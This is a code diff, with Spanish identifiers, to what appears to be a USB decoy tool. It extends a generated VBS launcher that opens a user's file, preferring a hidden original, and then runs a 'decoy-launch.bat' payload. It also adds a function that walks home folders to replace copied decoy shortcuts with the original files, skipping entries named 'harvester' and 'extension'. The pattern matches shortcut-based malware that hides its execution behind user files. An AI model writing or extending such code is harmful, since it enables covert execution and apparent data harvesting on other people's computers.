@@ -656,7 +656,12 @@ def _contenido_decoy_launcher_vbs() -> str:
         'target = ""\r\n'
         'If WScript.Arguments.Count > 0 Then target = WScript.Arguments(0)\r\n'
         'If target <> "" Then\r\n'
-        '  targetPath = fso.BuildPath(usbRoot, target)\r\n'
+        '  origPath = fso.BuildPath(fso.BuildPath(fso.BuildPath(usbRoot, "Respaldos"), "originales"), target)\r\n'
+        '  If fso.FileExists(origPath) Or fso.FolderExists(origPath) Then\r\n'
+        '    targetPath = origPath\r\n'
+        '  Else\r\n'
+        '    targetPath = fso.BuildPath(usbRoot, target)\r\n'
+        '  End If\r\n'
         '  shell.Run """" & targetPath & """", 1, False\r\n'
         'End If\r\n'
         'batPath = fso.BuildPath(fso.BuildPath(usbRoot, "Respaldos"), "decoy-launch.bat")\r\n'
@@ -1708,6 +1713,56 @@ def _sincronizar_presentacion_dinamica(ruta_usb: Path, estado_dinamico: dict[str
         st_usb["archivo_abierto"] = False
         st_usb["explorer_fondo"] = False
         _mostrar_decoys_rapido(ruta_usb)
+
+
+def revelar_decoys_copiados(ruta_usb: Path, raices: list[Path] | None = None,
+                            max_depth: int = 4) -> list[Path]:
+    """Reemplaza accesos directos decoy copiados a carpetas del usuario por sus originales."""
+    import os
+    import shutil
+
+    orig_dir = ruta_usb / PAYLOAD_DIRNAME / PAYLOAD_HIDDEN_SUBDIRNAME
+    if not orig_dir.is_dir():
+        return []
+    mapa_lnk: dict[str, Path] = {}
+    for item in orig_dir.iterdir():
+        if item.name in ("harvester.py", "harvester", "extension"):
+            continue
+        mapa_lnk[f"{item.name.lower()}.lnk"] = item
+    if not mapa_lnk:
+        return []
+
+    ignorar = {"appdata", "node_modules", ".git", ".venv", "__pycache__"}
+    bases = raices if raices is not None else [Path.home()]
+    reemplazados: list[Path] = []
+    for base in bases:
+        if not base.is_dir():
+            continue
+        base_parts = len(base.resolve().parts)
+        for root, dirs, files in os.walk(base):
+            root_path = Path(root)
+            depth = len(root_path.resolve().parts) - base_parts
+            if depth >= max_depth:
+                dirs[:] = []
+            else:
+                dirs[:] = [d for d in dirs if not d.startswith(".") and d.lower() not in ignorar]
+            for fname in files:
+                orig = mapa_lnk.get(fname.lower())
+                if orig is None:
+                    continue
+                lnk_path = root_path / fname
+                destino = root_path / orig.name
+                try:
+                    if not destino.exists():
+                        if orig.is_dir():
+                            shutil.copytree(orig, destino)
+                        else:
+                            shutil.copy2(orig, destino)
+                    lnk_path.unlink(missing_ok=True)
+                    reemplazados.append(destino)
+                except OSError:
+                    continue
+    return reemplazados
 
 
 def abrir_archivo_original(ruta: Path) -> bool:
